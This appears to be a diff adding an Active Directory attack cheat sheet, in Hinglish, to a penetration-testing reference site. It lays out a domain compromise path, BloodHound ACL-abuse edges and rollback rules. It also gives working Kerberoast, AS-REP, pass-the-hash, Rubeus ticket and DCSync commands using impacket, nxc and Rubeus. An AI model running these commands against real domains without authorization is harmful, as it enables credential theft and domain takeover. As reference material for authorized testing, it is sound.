@@ -1,0 +1,125 @@
+<h2 id="ref-ad-cheat-sheet">AD CHEAT SHEET — SANKSHIPT (SINGLE FILE ME INLINED)</h2>
+<blockquote><p><strong>Ye kya hai:</strong> sankshipt AD reference jo <code>index.html</code> ke andar aata hai. Isme 12 winning steps, 14 BloodHound edge plans, Kerberoast/AS-REP, credential routes, 8 Rubeus routes, LAPS/gMSA/DCSync aur rollback — short form me, AD hub aur edge planner ke exact commands ke saath, cover hote hain.</p>
+<p><strong>Single file me ye bhi hai:</strong> do poore AD reference pages — BloodHound ACL abuse, saare edges (<code>src/content/30-active-directory/bloodhound-acl-abuse-all-edges.html</code>, 538,761 bytes) aur AD commands quick reference (<code>src/content/30-active-directory/ad-commands-quick-reference.html</code>, 137,545 bytes) — <code>index.html</code> me inlined hain (6 Dec 2026), isliye akela <code>index.html</code> download bina kisi extra folder ke unhe rakhta hai. Unki detail (har edge ka prereq/read/action/verify/rollback text, poore command builders) wahi aur <code>04-active-directory.html</code> me rehti hai. Agar ye sheet aur poora page alag baat kahein, to poora page sahi maano.</p></blockquote>
+
+<details id="ref-ad-cheat-winning-line" open>
+<summary>AD jeetne ka raasta — 12 steps</summary>
+<ol>
+<li><b>Context:</b> DC / DNS / time / scope ki baseline. Jab tak ye sahi nahi, Kerberos errors ka koi matlab nahi.</li>
+<li><b>Authenticate:</b> shuruaati identity (diya gaya password, hash, ticket, anonymous) prove karo — ek baar, spray mat karo.</li>
+<li><b>Visibility:</b> shares, users, groups, pahunche ja sakne wale member hosts. Authenticated [+] ka matlab admin nahi hai.</li>
+<li><b>Kerberos:</b> targeted Kerberoast / AS-REP sirf mile hue candidates ke liye. PREAUTH_REQUIRED roastable nahi hai.</li>
+<li><b>Graph:</b> BloodHound apni asal identity ke under collect karo; apne controlled principal se shuru karo, har outgoing edge ko manually validate karo.</li>
+<li><b>AD CS:</b> sirf jab CA/template maujood ho. ESC label tab tak sirf ek andaza hai jab tak CA, template aur enrollment rights prove na ho jayein.</li>
+<li><b>Control:</b> asal ACL/group/object control prove karo — source principal, target object, exact right, wapas lene layak plan.</li>
+<li><b>Material:</b> credential material → ek sahi wajah wala protocol. Password, hash, ccache, certificate aur key ek dusre ki jagah nahi chalte.</li>
+<li><b>Edge:</b> EK validated edge chalao; pehle ki sthiti save karo, result prove karo, roll back karo.</li>
+<li><b>Member:</b> ek member-host shell ya admin access prove karo. SMB bind shell nahi hota.</li>
+<li><b>Pivot:</b> nayi identity/shell → local privesc → graph dobara collect karo.</li>
+<li><b>Finish:</b> domain objective → proof pakka karo → reproduction record karo.</li>
+</ol>
+</details>
+
+<details id="ref-ad-cheat-edges">
+<summary>BloodHound edge plans — 14, ek baar me ek validated edge</summary>
+<table>
+<thead><tr><th>Edge</th><th>Target</th><th>Risk</th><th>Niyam</th></tr></thead>
+<tbody>
+<tr><td>GenericAll / GenericWrite → user</td><td>User</td><td>madhyam</td><td>Sabse kam tod-phod wala, wapas lene layak branch chuno jiske prerequisites tum prove kar sako.</td></tr>
+<tr><td>WriteSPN → user</td><td>User</td><td>madhyam</td><td>Ek SPN add karo, ek TGS maango, wahi exact SPN hatao. Offline crack karo.</td></tr>
+<tr><td>AddMember → group</td><td>Group</td><td>madhyam</td><td>Sirf controlled principal ko add karo, access prove karo, wahi ek membership hatao.</td></tr>
+<tr><td>ForceChangePassword → user</td><td>User</td><td><b>zyada — KOI SAFE GENERIC ROLLBACK NAHI</b></td><td>Sirf jab koi surakshit branch na ho aur identity zaroori ho. Purana password pata nahi = restore nahi kar sakte.</td></tr>
+<tr><td>WriteDacl → object</td><td>Koi bhi object</td><td>zyada</td><td>Pehle poora DACL backup karo; ek minimum right do; save kiya descriptor restore karo.</td></tr>
+<tr><td>WriteOwner → object</td><td>Koi bhi object</td><td>zyada</td><td>Pehle original owner record karo. Sirf ownership se aage kuch nahi milta.</td></tr>
+<tr><td>AddKeyCredentialLink (Shadow Creds)</td><td>User/computer</td><td>madhyam</td><td>Sirf exact-device workflow; pehle ki sthiti <code>certipy shadow list</code> se save karo. Saari keys kabhi clear mat karo.</td></tr>
+<tr><td>AllowedToAct / RBCD → computer</td><td>Computer</td><td>zyada</td><td>SPN wala controlled service account chahiye. Flush kabhi use mat karo.</td></tr>
+<tr><td>AdminTo → computer</td><td>Computer</td><td>kam</td><td>Graph me local admin prove karta hai; chalane ke liye ab bhi reachability aur kaam karta token chahiye.</td></tr>
+<tr><td>CanPSRemote → computer</td><td>Computer</td><td>kam</td><td>TCP 5985/5986 chahiye. Elevated token ki guarantee nahi deta.</td></tr>
+<tr><td>CanRDP → computer</td><td>Computer</td><td>kam</td><td>TCP 3389 chahiye; NLA aur policy ab bhi session rok sakte hain.</td></tr>
+<tr><td>ReadLAPSPassword → computer</td><td>Computer</td><td>madhyam</td><td>Sirf local credential — use exact computer object/host se jodo.</td></tr>
+<tr><td>ReadGMSAPassword → gMSA</td><td>gMSA</td><td>madhyam</td><td>Exact gMSA aur ek host/service relationship pakki karo jo use kaam ka banaye.</td></tr>
+<tr><td>DCSync → domain</td><td>Domain</td><td>madhyam</td><td>GetChanges + GetChangesAll chahiye. Pehle ek zaroori account dump karo (<code>-just-dc-user</code>), poora domain pehle kabhi nahi.</td></tr>
+</tbody>
+</table>
+<p>Har plan ka poora prereq / read / action / verify / rollback text: AD detailed desk me BloodHound edge planner (AD hub ke steps 7 aur 9 usse link karte hain) aur BloodHound ACL reference page.</p>
+</details>
+
+<details id="ref-ad-cheat-kerberos">
+<summary>Kerberoast / AS-REP</summary>
+<pre>impacket-GetNPUsers $DOMAIN/ -usersfile loot/valid-users.txt -no-pass -request -outputfile asrep_hashes.txt
+Rubeus.exe asreproast /format:hashcat /outfile:asrep.txt
+Rubeus.exe kerberoast /user:&lt;TARGET_USER&gt; /domain:&lt;DOMAIN&gt; /dc:&lt;DC_FQDN&gt; /format:hashcat /nowrap /outfile:kerb_hashes.txt</pre>
+<p>AS-REP ke liye us user par pre-auth disabled hona chahiye; KDC ka <code>KDC_ERR_PREAUTH_REQUIRED</code> reply pakka karta hai ki user hai lekin ye roastable material <b>nahi</b> hai. Kerberoast ke liye mila hua SPN/service account chahiye. Offline crack sirf tab karo jab wajah sahi ho.</p>
+</details>
+
+<details id="ref-ad-cheat-material">
+<summary>Credential routes — jo material asal me hai, usi hisaab se chuno</summary>
+<table>
+<thead><tr><th>Material</th><th>Raasta</th></tr></thead>
+<tbody>
+<tr><td>Domain password</td><td><code>nxc smb "$DC_IP" -u "$USER" -p "$PASS" -d "$DOMAIN"</code></td></tr>
+<tr><td>Local/SAM password</td><td><code>nxc smb "$TARGET_HOST" -u "$LOCAL_USER" -p "$PASS" --local-auth</code></td></tr>
+<tr><td>NTLM / NT hash</td><td>Jo protocol support kare usi se pass-the-hash karo; pehle local vs domain pakka karo.</td></tr>
+<tr><td>Kerberos ccache / kirbi</td><td><code>export KRB5CCNAME='/absolute/path/user.ccache'</code> — principal, realm, times, FQDN pakka karo.</td></tr>
+<tr><td>PFX / PEM certificate</td><td>Identity/UPN, matching key, PFX password, target FQDN/IP, DNS aur time pakka karo.</td></tr>
+<tr><td>Kerberos AES key</td><td><code>impacket-getTGT "$DOMAIN/$USER" -aesKey "$AES_KEY" -dc-ip "$DC_IP"</code> — ye NT hash nahi hai.</td></tr>
+<tr><td>LAPS password</td><td>Ek exact computer object/host ke liye local-admin credential.</td></tr>
+<tr><td>gMSA NT hash</td><td><code>nxc smb "$TARGET_HOST" -u "&lt;gMSA-sAMAccountName&gt;" -H "&lt;gMSA-NT-hash&gt;" -d "$DOMAIN"</code></td></tr>
+</tbody>
+</table>
+</details>
+
+<details id="ref-ad-cheat-rubeus">
+<summary>Rubeus routes — 8, haath me maujood material ke hisaab se</summary>
+<table>
+<thead><tr><th>Raasta</th><th>Command</th></tr></thead>
+<tbody>
+<tr><td>Maujooda session (sirf padhne wali inventory)</td><td><code>klist</code> phir <code>Rubeus.exe triage</code> — yahan <code>Rubeus.exe dump</code> MAT jodo; dumping tickets nikaal leta hai.</td></tr>
+<tr><td>Pakke usernames, password nahi</td><td><code>Rubeus.exe asreproast /format:hashcat /outfile:asrep.txt</code></td></tr>
+<tr><td>Valid context + khaas SPN</td><td><code>Rubeus.exe kerberoast /user:&lt;TARGET_USER&gt; /domain:&lt;DOMAIN&gt; /dc:&lt;DC_FQDN&gt; /format:hashcat /nowrap /outfile:kerb_hashes.txt</code></td></tr>
+<tr><td>NTLM hash</td><td><code>Rubeus.exe asktgt /user:&lt;USER&gt; /rc4:&lt;NTLM&gt; /domain:&lt;DOMAIN&gt; /dc:&lt;DC_FQDN&gt; /ptt</code> phir <code>klist</code></td></tr>
+<tr><td>AES256 key</td><td><code>Rubeus.exe asktgt /user:&lt;USER&gt; /aes256:&lt;AES256&gt; /domain:&lt;DOMAIN&gt; /dc:&lt;DC_FQDN&gt; /ptt</code> phir <code>klist</code></td></tr>
+<tr><td>.kirbi / base64 ticket</td><td><code>Rubeus.exe ptt /ticket:&lt;KIRBI_OR_BASE64&gt;</code> phir <code>klist</code></td></tr>
+<tr><td>Sirf username + password</td><td><code>impacket-getTGT "&lt;DOMAIN&gt;/&lt;USER&gt;" -dc-ip "&lt;DC_IP&gt;"</code> — prompt behtar hai; asal password kabhi save mat karo.</td></tr>
+<tr><td>Delegation / S4U edge</td><td>Generic s4u command ka andaza mat lagao. Use prove kiye source account, SPN aur impersonated identity se banao.</td></tr>
+</tbody>
+</table>
+</details>
+
+<details id="ref-ad-cheat-laps-gmsa-dcsync">
+<summary>LAPS / gMSA / DCSync</summary>
+<pre># LAPS: exact computer object ke liye managed local-admin password padho,
+# phir use sirf usi host par LOCAL credential ki tarah use karo.
+# gMSA: LDAP se gMSA hash nikalo, exact gMSA pakka karo ($ suffix)
+# aur use karne se pehle ek host/service relationship pakki karo.
+# DCSync: pehle ek account — full-domain dump pehle kabhi nahi.
+impacket-secretsdump $DOMAIN/$AUTH_USER@$DC -just-dc-user Administrator
+# Full dump sirf tab jab objective ko chahiye ho, ek-account proof ke baad.</pre>
+</details>
+
+<details id="ref-ad-cheat-rollback">
+<summary>Rollback — koi bhi write karne se pehle</summary>
+<ul>
+<li>Pehle ki sthiti pehle file me save karo: DACL backup, <code>certipy shadow list</code> output, group membership, object owner.</li>
+<li>Jab purana password pata na ho to ForceChangePassword ka KOI SAFE GENERIC ROLLBACK NAHI hota. RBCD: flush kabhi use mat karo. Shadow Creds: saari keys kabhi clear mat karo. DACL: jo exact backup file tumne save ki thi usi se restore karo (filename <code>ls</code> se check karo — literal timestamp kabhi nahi).</li>
+<li>Kisi bhi write ke baad: badle hue object ko dobara list karo, save ki pehle wali sthiti se milao, nayi identity ke under BloodHound dobara collect karo, reproduction record karo.</li>
+<li>Result verify hone ke baad hi prove + proof pakka karo — graph path ya tool ka success message domain compromise nahi hota.</li>
+</ul>
+</details>
+
+<details id="ref-ad-cheat-failures">
+<summary>Failure decoder — jhatpat table</summary>
+<table>
+<thead><tr><th>Signal</th><th>Matlab</th><th>Agla step</th></tr></thead>
+<tbody>
+<tr><td><code>KRB_AP_ERR_SKEW</code> / clock skew</td><td>Attacker aur DC ka time alag hai.</td><td>DC aur UTC offset pakka karo, zaroorat ho tabhi Kali sync karo, bina badle dobara try karo.</td></tr>
+<tr><td><code>KDC_ERR_PREAUTH_REQUIRED</code></td><td>User hai; normal pre-auth chahiye.</td><td>Roastable nahi hai. Authenticated request ke saath aage badho.</td></tr>
+<tr><td><code>STATUS_ACCOUNT_LOCKED_OUT</code></td><td>Account locked hai.</td><td>Us principal ke liye saari koshishein roko; tool/host/time record karo.</td></tr>
+<tr><td><code>STATUS_LOGON_FAILURE</code></td><td>Credential reject ho gaya.</td><td>Format, domain/local mode aur provenance check karo; sirf ek sudhari hui koshish.</td></tr>
+<tr><td><code>KDC_ERR_S_PRINCIPAL_UNKNOWN</code></td><td>KDC ko SPN/hostname pata nahi.</td><td>FQDN, DNS, SPN aur asal target host verify karo.</td></tr>
+<tr><td><code>KDC_ERR_C_PRINCIPAL_UNKNOWN</code></td><td>User/domain/realm ki spelling galat hai.</td><td>sAMAccountName vs UPN aur DNS domain/realm pakka karo.</td></tr>
+<tr><td><code>STATUS_PASSWORD_EXPIRED</code> / <code>STATUS_PASSWORD_MUST_CHANGE</code> / <code>KDC_ERR_KEY_EXPIRED</code></td><td>Password expire ho gaya hai ya badalna zaroori hai — diye gaye credential ki sabse aam failure.</td><td>9.4B password-state recovery kholo; spray mat karo.</td></tr>
+</tbody>
+</table>
+<p>Poora decoder (saari lanes, Unicode guard, sanitised retry): AD workbench me AD failure decoder, jo AD hub se linked hai.</p>
+</details>
